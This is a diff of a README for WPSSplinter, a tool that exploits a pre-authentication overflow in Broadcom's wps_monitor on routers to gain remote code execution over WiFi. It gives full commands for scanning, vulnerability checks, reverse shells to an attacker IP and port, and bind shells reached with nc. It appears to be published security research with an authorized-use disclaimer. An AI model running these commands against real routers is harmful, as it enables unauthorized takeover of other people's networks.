@@ -11,6 +11,7 @@ The overflow is reachable before any authentication. An attacker within WiFi ran
 
 Based on Quentin Kaiser's [broadcom-wps](https://github.com/qkaiser/broadcom-wps) research. 
 
+<br>
 
 ## Usage
 
@@ -32,23 +33,42 @@ RCE payloads:
 | `--bindport PORT` | Bind shell - connect with `nc <router_ip> PORT` |
 | `--lhost IP --lport PORT` | Reverse shell - start `nc -lvnp PORT` first |
 
+<br>
 
 ## Examples
 
+Scan and check all nearby networks:
+
 ```bash
-# Scan and check all nearby networks
 sudo python3 WPSSplinter.py -i wlan0mon --mode analyze
-
-# Check one AP by SSID
-sudo python3 WPSSplinter.py -i wlan0mon -s "MOVISTAR_XXXX" --mode check
-
-# Reverse shell
-sudo python3 WPSSplinter.py -i wlan0mon -b CC:ED:DC:90:9F:05 --mode rce --lhost 192.168.1.100 --lport 4444
-
-# Bind shell
-sudo python3 WPSSplinter.py -i wlan0mon -b CC:ED:DC:90:9F:05 --mode rce --bindport 31337
 ```
 
+Check one AP by SSID (-s) or BSSID (-b):
+
+```bash
+sudo python3 WPSSplinter.py -i wlan0mon -s vulnerable --mode check
+```
+
+![check](https://raw.githubusercontent.com/ricardojoserf/ricardojoserf.github.io/refs/heads/master/images/wpssplinter/check.png)
+
+Bind shell:
+
+```bash
+sudo python3 WPSSplinter.py -i wlan0mon -s vulnerable --mode rce --bindport 1337
+```
+
+Reverse shell:
+
+```bash
+sudo python3 WPSSplinter.py -i wlan0mon -s vulnerable --mode rce --lhost 192.168.1.36 --lport 443
+```
+
+![rev0](https://raw.githubusercontent.com/ricardojoserf/ricardojoserf.github.io/refs/heads/master/images/wpssplinter/reversa0.png)
+
+![rev1](https://raw.githubusercontent.com/ricardojoserf/ricardojoserf.github.io/refs/heads/master/images/wpssplinter/reversa1.png)
+
+
+<br>
 
 ## Requirements
 
@@ -61,10 +81,14 @@ sudo airmon-ng start wlan0
 ```
 
 
+<br>
+
 ## Target
 
 Developed and tested against MitraStar GPT-2541GNAC. Other routers running the same Broadcom `wps_monitor` binary may be exploitable with this same tool: the overflow and struct layout are specific to the binary, not the router model.
 
+
+<br>
 
 ## How it works
 
@@ -79,10 +103,14 @@ Developed and tested against MitraStar GPT-2541GNAC. Other routers running the s
 Shellcodes are MIPS32 BE and use `fork()` so the parent `wps_monitor` exits cleanly while the child runs the payload (reverse shell, bind shell or file creation proof).
 
 
+<br>
+
 ## Disclaimer
 
 Authorized security testing and research only. Only use against devices you own or have explicit written permission to test. Unauthorized access to computer systems is illegal.
 
+
+<br>
 
 ## Credits
 
